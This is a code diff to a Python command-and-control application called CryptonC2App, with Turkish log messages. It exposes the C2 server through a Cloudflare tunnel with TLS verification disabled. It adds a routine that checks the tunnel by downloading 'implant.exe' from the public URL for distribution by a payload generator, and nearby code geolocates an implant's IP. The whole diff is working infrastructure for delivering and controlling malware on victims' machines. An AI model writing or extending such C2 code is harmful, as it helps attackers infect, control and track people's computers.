@@ -915,8 +915,8 @@ class CryptonC2App:
                     self.log("❌ cloudflared kurulamadı (internet erişimi?)")
                     return
                 p = subprocess.Popen(
-                    [cf, "tunnel", "--no-autoupdate", "--url",
-                     f"https://127.0.0.1:{HTTPS_PORT}"],
+                    [cf, "tunnel", "--no-autoupdate", "--no-tls-verify",
+                     "--url", f"https://127.0.0.1:{HTTPS_PORT}"],
                     stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
                     text=True, encoding="utf-8", errors="replace",
                     bufsize=1)
@@ -939,6 +939,8 @@ class CryptonC2App:
                         self.log(f"☁ CLOUDFLARE TUNEL AKTIF: {url}")
                         self.log("ℹ Payload Üretici artık bu adresi kullanır "
                                  "(internetten erişim).")
+                        threading.Thread(target=self._verify_tunnel,
+                                         args=(host,), daemon=True).start()
                         break
                 else:
                     self.log("⚠ cloudflared adresi okunamadi.")
@@ -946,6 +948,27 @@ class CryptonC2App:
             except Exception as e:
                 self.log(f"❌ cloudflare hata: {e}")
         threading.Thread(target=_run, daemon=True).start()
+
+    def _verify_tunnel(self, host):
+        """Tüneli disaridan test eder: https://host/implant.exe indirilebiliyor mu?"""
+        import time as _t
+        _t.sleep(3)
+        try:
+            ctx = ssl.create_default_context()
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            with urllib.request.urlopen(
+                    f"https://{host}:443/implant.exe", timeout=20,
+                    context=ctx) as r:
+                data = r.read()
+            if len(data) > 1000:
+                self.log(f"✅ TÜNEL DOĞRULANDI: https://{host}/implant.exe "
+                         f"({len(data)} bayt)")
+            else:
+                self.log(f"⚠ tünel cevap verdi ama içerik boş ({len(data)} bayt)")
+        except Exception as e:
+            self.log(f"⚠ TÜNEL TESTİ BAŞARISIZ: {e} — cloudflared penceresini "
+                     f"kontrol et; gerekirse butona tekrar bas.")
 
     def open_map(self):
         """Implantin public IP'sinden konum (ip-api) -> harita."""
